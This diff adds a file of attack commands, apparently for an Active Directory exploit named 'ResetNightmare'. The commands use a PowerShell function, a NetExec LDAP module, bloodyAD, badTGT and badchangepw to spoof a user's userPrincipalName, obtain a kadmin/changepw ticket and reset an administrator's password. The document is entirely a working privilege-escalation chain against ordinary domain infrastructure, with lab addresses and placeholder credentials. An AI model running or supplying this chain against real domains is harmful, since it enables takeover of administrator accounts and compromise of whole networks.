@@ -1,0 +1,12 @@
+. .\ResetNightmare.ps1
+Invoke-ResetNightmare `
+-TargetAccount "victim" `
+-TargetNewPassword "NewP@ssw0rd!" `
+-UPNUser "controlledUser" `
+-UPNUserPassword "ControlledP@ss!"
+nxc ldap 10.10.10.10 -u user -p password -M resetnightmare -o TARGET='administrator' NEW_PASSWORD='P@ssw0rd' UPN_USER='nxc$' UPN_PASSWORD='Password123!'
+bloodyAD -H 10.10.10.10 -d domain.lab -u Attacker -p 'Password123!' get object 'DemoAdmin1' --attr sAMAccountName
+bloodyAD -H 10.10.10.10 -d domain.lab -u Attacker -p 'Password123!' set object UPNUser userPrincipalName -v DemoAdmin1
+badTGT 'kerberos+pw://domain.lab\DemoAdmin1:Password123!@10.10.10.10/?ptype=10' --ccache UPNUser.ccache --sname kadmin/changepw
+bloodyAD -H 10.10.10.10 -d domain.lab -u Attacker -p 'Password123!' set object UPNUser userPrincipalName -v UPNUser
+badchangepw 'kerberos+ccache://domain.lab\DemoAdmin1:UPNUser.ccache@10.10.10.10' 'newAdminPwd1!'
